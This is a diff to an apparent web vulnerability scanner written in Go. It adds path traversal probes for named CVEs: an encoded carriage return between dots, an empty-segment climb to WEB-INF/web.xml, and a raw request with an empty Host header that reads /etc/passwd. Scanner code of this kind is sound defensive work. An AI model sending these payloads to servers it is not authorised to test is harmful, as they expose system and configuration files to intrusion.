@@ -46,6 +46,11 @@ var staticClimbs = []struct{ name, up, slash, detour string }{
 	{"dot-encoded-slashes-first", "..%2F", "%2F", "." + strings.Repeat("%2F", staticDepth+1)},
 	{"encoded-dots", "%2e%2e/", "/", ""},
 	{"half-encoded-dots", ".%2e/", "/", ""},
+	// A carriage return between the dots, encoded: Nostromo's nhttpd
+	// before 1.9.7 decodes the request, looks for "/../" in it (".\r." is
+	// not ".."), then copies the request line dropping every \r, and the
+	// path climbs (CVE-2019-16278).
+	{"cr-dots", ".%0d./", "/", ""},
 	{"double-encoded-slash", "..%252f", "%252f", ""},
 	{"double-encoded-dots", "%%32%65%%32%65/", "/", ""},
 	{"backslash", `..%5c`, `%5c`, ""},
@@ -141,6 +146,9 @@ func (StaticTraversal) Meta() engine.Meta {
 // (CVE-2021-41773, CVE-2021-42013), though they answer 404 themselves.
 var apacheAliases = []string{"/cgi-bin", "/icons"}
 
+// htmlFile is a path naming an HTML file.
+var htmlFile = regexp.MustCompile(`(?i)\.html?$`)
+
 // staticPrefixes are the directories to climb out of: the root; Apache's
 // aliases where the server is Apache httpd; those of the products the scan
 // recognized (internal/endpoints: Grafana's plugins, Flink's logs), which
@@ -165,7 +173,9 @@ func staticPrefixes(ctx context.Context, env *engine.Env) []string {
 	// rest in their order.
 	byTop := map[string]string{}
 	for _, c := range cands {
-		if path.Dir(c[1]) != c[0] || !staticFile.MatchString(c[1]) {
+		// A static file, or a page served as a file (Streamlit's components:
+		// an index.html in a frame).
+		if path.Dir(c[1]) != c[0] || (!staticFile.MatchString(c[1]) && !htmlFile.MatchString(c[1])) {
 			continue
 		}
 		top := "/" + strings.SplitN(strings.TrimPrefix(c[0], "/"), "/", 2)[0]
@@ -216,10 +226,15 @@ var webinfForms = []struct{ name, path string }{
 
 var webXMLRoot = regexp.MustCompile(`<web-app[\s>]`)
 
+// maxWebinfDirs bounds the site's directories tried with //../.
+const maxWebinfDirs = 4
+
 // webinf asks, on Java, for /WEB-INF/web.xml as written (refused) and
-// through each disguised dot segment: the deployment descriptor served
-// that way is the finding.
-func webinf(ctx context.Context, env *engine.Env) *finding.Finding {
+// through each disguised dot segment, then after each of the site's
+// top-level directories and //../ (Gitblit's /resources//../, Jetty 9.2
+// resolving the ../ against the empty segment, CVE-2022-31268): the
+// deployment descriptor served that way is the finding.
+func webinf(ctx context.Context, env *engine.Env, dirs []string) *finding.Finding {
 	if !stack.Of(env).Shows(stack.Language, "java") {
 		return nil
 	}
@@ -238,7 +253,16 @@ func webinf(ctx context.Context, env *engine.Env) *finding.Finding {
 	if plain := get("/WEB-INF/web.xml"); plain == nil || webXMLRoot.Match(plain.Body) {
 		return nil // unreachable, or served anyway (another finding's)
 	}
-	for _, f := range webinfForms {
+	forms := append([]struct{ name, path string }(nil), webinfForms...)
+	n := 0
+	for _, d := range dirs {
+		if d == "" || strings.Count(d, "/") != 1 || n >= maxWebinfDirs {
+			continue
+		}
+		n++
+		forms = append(forms, struct{ name, path string }{"webinf-empty-segment", d + "//../WEB-INF/web.xml"})
+	}
+	for _, f := range forms {
 		ex := get(f.path)
 		if ex == nil || !webXMLRoot.Match(ex.Body) {
 			continue
@@ -252,6 +276,36 @@ func webinf(ctx context.Context, env *engine.Env) *finding.Finding {
 			Location: finding.Location{URL: env.Target.Scheme + "://" + env.Target.Host + f.path, Method: http.MethodGet}, Evidence: ev}
 	}
 	return nil
+}
+
+// emptyHost asks for /etc/passwd with an empty Host header: a server in
+// virtual host mode that opens <host>/<path> under its root opens
+// /etc/passwd itself (mini_httpd before 1.30, CVE-2018-18778). The
+// request is written by hand (Go's client won't send an empty Host).
+func emptyHost(ctx context.Context, env *engine.Env) *finding.Finding {
+	const raw = "/etc/passwd"
+	hdr := "GET " + raw + " HTTP/1.1\r\nHost: \r\nUser-Agent: " + env.HTTP.UserAgent() +
+		"\r\nAccept: */*\r\nConnection: close\r\n\r\n"
+	u := *env.Target
+	u.Path, u.RawPath, u.RawQuery = raw, "", ""
+	req := &http.Request{Method: http.MethodGet, URL: &u, Proto: "HTTP/1.1", ProtoMajor: 1, ProtoMinor: 1,
+		Header: http.Header{"Host": {""}}}
+	ex, err := env.HTTP.SendRaw(ctx, env.Target, []byte(hdr), req)
+	if err != nil || ex.Response.StatusCode != http.StatusOK {
+		return nil
+	}
+	m := staticPasswd.Find(ex.Body)
+	if m == nil {
+		return nil
+	}
+	ev := ex.Evidence()
+	ev.Payload = "GET /etc/passwd with an empty Host header"
+	ev.Highlight = string(m)
+	ev.Data = map[string]string{"technique": "empty-host", "file": "/etc/passwd",
+		"shown": "/etc/passwd was served for a request whose Host header was empty: the server joined the empty host " +
+			"name to the path and opened the absolute path"}
+	return &finding.Finding{RuleID: ruleStaticTraversal, Confidence: finding.ConfidenceCertain,
+		Location: finding.Location{URL: u.String(), Method: http.MethodGet, Parameter: "Host", ParameterIn: "header"}, Evidence: ev}
 }
 
 // listing asks for raw, sent as written, and returns the answer when it's
@@ -313,7 +367,7 @@ func rewriteTruncation(ctx context.Context, env *engine.Env, prefixes []string) 
 			ev.Payload = raw
 			ev.Highlight = strings.TrimSpace(string(m))
 			ev.Data = map[string]string{"technique": "rewrite-truncation", "directory": prefix + "/",
-				"cve": "CVE-2024-38475 (Apache httpd before 2.4.60: mod_rewrite)",
+				"cve": "CVE-2024-38474 and CVE-2024-38475 (Apache httpd before 2.4.60: mod_rewrite)",
 				"shown": f.path + " was served through " + prefix + "/ with a %3F after it, which cut off what the rewrite " +
 					"rule appends; without the %3F it isn't"}
 			return &finding.Finding{RuleID: ruleStaticTraversal, Confidence: finding.ConfidenceCertain,
@@ -325,12 +379,16 @@ func rewriteTruncation(ctx context.Context, env *engine.Env, prefixes []string) 
 }
 
 func (StaticTraversal) Run(ctx context.Context, env *engine.Env) error {
-	if f := webinf(ctx, env); f != nil {
+	prefixes := staticPrefixes(ctx, env)
+	if f := webinf(ctx, env, prefixes); f != nil {
 		env.Emit(*f)
 		return nil
 	}
 	java := stack.Of(env).Shows(stack.Language, "java")
-	prefixes := staticPrefixes(ctx, env)
+	if f := emptyHost(ctx, env); f != nil {
+		env.Emit(*f)
+		return nil
+	}
 	if f := rewriteTruncation(ctx, env, prefixes); f != nil {
 		env.Emit(*f)
 		return nil
